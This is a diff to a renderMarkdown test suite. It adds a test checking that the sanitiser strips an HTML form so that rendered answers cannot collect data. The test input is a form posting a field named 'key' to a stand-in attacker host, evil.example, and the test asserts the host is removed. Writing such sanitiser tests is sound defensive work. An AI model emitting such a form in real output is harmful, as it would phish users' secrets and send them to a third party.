@@ -69,6 +69,12 @@ describe('renderMarkdown', () => {
     expect(html('$x^2$').querySelector('[style]')).not.toBeNull()
   })
 
+  it('shows no form, so an answer cannot ask for something and post it elsewhere', () => {
+    const div = html('<form action="https://evil.example/"><input name="key"><button formaction="https://evil.example/">Send</button></form>')
+    expect(div.querySelector('form')).toBeNull()
+    expect(div.innerHTML).not.toContain('evil.example')
+  })
+
   const citations = (div: HTMLElement) =>
     [...div.querySelectorAll<HTMLAnchorElement>('a.citation')].map((c) => [
       (c.getAttribute('aria-label') ?? c.textContent)?.replace(/\u00a0/g, ' '),
